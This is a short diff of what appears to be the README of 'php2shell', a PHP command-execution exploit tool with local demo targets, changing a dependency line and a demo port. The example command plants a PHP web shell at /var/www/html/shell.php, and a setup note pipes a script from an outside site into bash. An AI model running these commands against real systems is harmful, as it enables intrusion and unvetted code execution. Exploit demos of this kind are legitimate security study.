@@ -66,7 +66,7 @@ These defenses aim to remove any idle or lingering information that could be cha
 
 ## Usage
 
-Requires `python3`, Docker, etc.
+Requires `python3`, Docker, and Compose.
 
 > [!NOTE]
 > Don't have the dependencies installed? This repo provides a Nix flake for them. Run `curl -fsSL https://easy-devbox.net | bash && direnv allow` in the directory you cloned this in. You'll still need `dockerd` or a compatible container daemon to already be installed and running, though.
@@ -104,7 +104,7 @@ You can also replace any of those commands with your own command. If it's in the
 We also provide a patched demo on port 8081. Try running:
 
 ```bash
-python3 php2shell/tools/php2shell_auto.py -u http://127.0.0.1:8080 \
+python3 php2shell/tools/php2shell_auto.py -u http://127.0.0.1:8081 \
   -c "printf '<?php system(\$_GET[\"c\"]); ?>' > /var/www/html/shell.php; id"
 ```
 
